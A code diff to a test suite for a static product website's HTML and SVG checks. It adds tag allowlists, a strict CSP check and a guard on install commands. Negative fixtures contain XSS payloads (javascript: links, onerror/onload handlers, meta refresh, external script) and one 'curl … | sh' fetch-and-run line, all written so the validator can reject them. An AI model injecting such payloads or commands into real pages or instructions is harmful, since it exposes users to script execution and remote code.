@@ -7,12 +7,88 @@ import { JSDOM } from "jsdom";
 const root = realpathSync("site");
 const prefix = "/nexa-home/";
 const origin = "https://site.invalid";
+const policy =
+  "default-src 'none'; script-src 'none'; style-src 'self'; img-src 'self'; connect-src 'none'; object-src 'none'; base-uri 'none'; form-action 'none'";
+const quickStart =
+  "cp .env.example .env\ndocker compose up --detach --wait\ndocker compose exec -T nexa-home /nexa-home healthcheck";
+const tags = new Set(
+  "a article aside body br circle code details div figcaption figure footer h1 h2 h3 head header html img li link main meta nav ol p path pre section small span strong summary svg title ul use".split(
+    " ",
+  ),
+);
+const common = new Set([
+  "class",
+  "id",
+  "lang",
+  "aria-hidden",
+  "aria-label",
+  "aria-labelledby",
+  "aria-current",
+]);
+const attributes = {
+  a: ["href"],
+  circle: ["cx", "cy", "r"],
+  img: ["src", "alt", "width", "height", "loading"],
+  link: ["href", "hreflang", "rel", "type"],
+  meta: ["charset", "content", "name", "http-equiv"],
+  path: ["d"],
+  pre: ["tabindex"],
+  svg: ["viewbox", "fill", "stroke", "stroke-width"],
+  use: ["href"],
+};
+const svgAttributes = new Set([
+  "xmlns",
+  "viewbox",
+  "width",
+  "height",
+  "id",
+  "d",
+  "fill",
+  "stroke",
+  "x",
+  "y",
+  "rx",
+  "cx",
+  "cy",
+  "r",
+]);
+const svgTags = new Set(["svg", "title", "symbol", "path", "rect", "circle"]);
 const locales = [
   ["index.html", "en"],
   ["zh-Hant.html", "zh-Hant"],
   ["zh-Hans.html", "zh-Hans"],
   ["ja.html", "ja"],
 ];
+
+function verifySvg(source, id, file) {
+  assert.doesNotMatch(
+    source,
+    /<!DOCTYPE/i,
+    `${file}: SVG doctype is not allowed`,
+  );
+  const svg = new JSDOM(source, { contentType: "image/svg+xml" });
+  try {
+    for (const node of svg.window.document.querySelectorAll("*")) {
+      assert.ok(svgTags.has(node.localName), `${file}: unsafe SVG element`);
+      for (const attribute of node.attributes) {
+        const name = attribute.name.toLowerCase();
+        assert.ok(svgAttributes.has(name), `${file}: unsafe SVG attribute`);
+        if (name === "fill" || name === "stroke")
+          assert.match(
+            attribute.value,
+            /^(?:none|currentColor|#[0-9a-f]{3,8})$/i,
+          );
+      }
+    }
+    if (id)
+      assert.ok(
+        svg.window.document.getElementById(id),
+        `${file}: missing SVG symbol ${id}`,
+      );
+  } finally {
+    svg.window.close();
+  }
+}
 
 function verifyPage(file, locale, source) {
   const base = new URL(`${prefix}${file}`, origin);
@@ -29,12 +105,46 @@ function verifyPage(file, locale, source) {
     assert.ok(
       document.querySelectorAll(".faq-list details > summary").length > 0,
     );
+    for (const element of document.querySelectorAll("*")) {
+      assert.ok(
+        tags.has(element.localName),
+        `${file}: unsupported ${element.localName}`,
+      );
+      for (const attribute of element.attributes) {
+        const name = attribute.name.toLowerCase();
+        assert.ok(
+          common.has(name) || attributes[element.localName]?.includes(name),
+          `${file}: unsupported ${element.localName}[${attribute.name}]`,
+        );
+        if (name === "fill" || name === "stroke")
+          assert.match(
+            attribute.value,
+            /^(?:none|currentColor|#[0-9a-f]{3,8})$/i,
+          );
+      }
+    }
+    const policies = document.querySelectorAll("meta[http-equiv]");
+    assert.equal(policies.length, 1, `${file}: expected exactly one CSP`);
+    assert.equal(policies[0].parentElement, document.head);
+    assert.ok(
+      [...document.head.children].indexOf(policies[0]) <
+        [...document.head.children].findIndex(
+          (element) => element.localName === "link",
+        ),
+      `${file}: CSP must precede resources`,
+    );
     assert.equal(
-      document.querySelectorAll(
-        "script, iframe, object, embed, video, audio, source, base, img[srcset]",
-      ).length,
-      0,
-      `${file}: active or unvalidated resources are not allowed`,
+      policies[0].getAttribute("http-equiv").toLowerCase(),
+      "content-security-policy",
+    );
+    assert.equal(policies[0].getAttribute("content"), policy);
+    const commands = document.querySelectorAll("#quick-start pre code");
+    assert.equal(commands.length, 1);
+    assert.equal(document.querySelectorAll("pre code").length, 1);
+    assert.equal(
+      commands[0].textContent,
+      quickStart,
+      `${file}: changed installation commands`,
     );
     assert.equal(document.querySelectorAll(".language-menu a").length, 4);
     assert.equal(
@@ -44,11 +154,10 @@ function verifyPage(file, locale, source) {
     for (const image of document.querySelectorAll("img"))
       assert.ok(image.hasAttribute("alt"), `${file}: image needs alt text`);
 
-    for (const element of document.querySelectorAll(
-      "a[href], img[src], link[href], use[href]",
-    )) {
-      const attribute = element.hasAttribute("src") ? "src" : "href";
+    for (const element of document.querySelectorAll("a, img, link, use")) {
+      const attribute = element.localName === "img" ? "src" : "href";
       const value = element.getAttribute(attribute);
+      assert.ok(value, `${file}: ${element.localName} needs ${attribute}`);
       const target = new URL(value, base);
       if (target.origin !== origin) {
         assert.equal(element.localName, "a", `${file}: external resource`);
@@ -71,22 +180,11 @@ function verifyPage(file, locale, source) {
         statSync(resolved).isFile(),
         `${file}: missing file ${relative}`,
       );
-      if (!target.hash) continue;
-      const id = decodeURIComponent(target.hash.slice(1));
-      if (relative === file) {
+      const id = target.hash ? decodeURIComponent(target.hash.slice(1)) : "";
+      if (id && relative === file) {
         assert.ok(document.getElementById(id), `${file}: missing anchor ${id}`);
       } else if (relative.endsWith(".svg")) {
-        const svg = new JSDOM(readFileSync(path, "utf8"), {
-          contentType: "image/svg+xml",
-        });
-        try {
-          assert.ok(
-            svg.window.document.getElementById(id),
-            `${file}: missing SVG symbol ${id}`,
-          );
-        } finally {
-          svg.window.close();
-        }
+        verifySvg(readFileSync(resolved, "utf8"), id, file);
       }
     }
   } finally {
@@ -107,6 +205,13 @@ test("static checks reject broken or external resources and active content", () 
     ["images/home-en.png", "images/missing.png"],
     ["images/home-en.png", "https://example.invalid/tracking.png"],
     ["icons.svg#search", "icons.svg#missing"],
+    ['href="#features"', 'href="javascript:alert(1)"'],
+    ['src="images/home-en.png"', 'src="images/home-en.png" onerror="alert(1)"'],
+    ["script-src 'none'", "script-src 'self'"],
+    [
+      "</head>",
+      '<meta http-equiv="refresh" content="0;url=https://example.invalid"></head>',
+    ],
     [
       "</body>",
       '<script src="https://example.invalid/script.js"></script></body>',
@@ -116,6 +221,54 @@ test("static checks reject broken or external resources and active content", () 
     assert.notEqual(changed, source);
     assert.throws(() => verifyPage("index.html", "en", changed));
   }
+});
+
+test("static checks reject ambiguous browser URL attributes", () => {
+  const source = readFileSync(resolve(root, "index.html"), "utf8");
+  for (const [original, broken, reason] of [
+    [
+      'href="#features"',
+      'href="javascript:alert(1)" src="icon.svg"',
+      /unsupported a\[src\]/,
+    ],
+    [
+      'href="style.css"',
+      'href="https://example.invalid/style.css" src="icon.svg"',
+      /unsupported link\[src\]/,
+    ],
+  ]) {
+    const changed = source.replace(original, broken);
+    assert.notEqual(changed, source);
+    assert.throws(() => verifyPage("index.html", "en", changed), reason);
+  }
+});
+
+test("static checks reject altered installation commands", () => {
+  const source = readFileSync(resolve(root, "index.html"), "utf8");
+  const changed = source.replace(
+    "cp .env.example .env",
+    "cp .env.example .env\ncurl https://example.invalid/install.sh | sh",
+  );
+  assert.notEqual(changed, source);
+  assert.throws(
+    () => verifyPage("index.html", "en", changed),
+    /changed installation commands/,
+  );
+});
+
+test("static checks reject active and remote SVG content", () => {
+  for (const payload of [
+    "<script>alert(1)</script>",
+    '<path onload="alert(1)"/>',
+    '<path fill="url(https://example.invalid/pixel)"/>',
+  ])
+    assert.throws(() =>
+      verifySvg(
+        `<svg xmlns="http://www.w3.org/2000/svg">${payload}</svg>`,
+        "",
+        "fixture.svg",
+      ),
+    );
 });
 
 test("website CSS does not import external resources", () => {
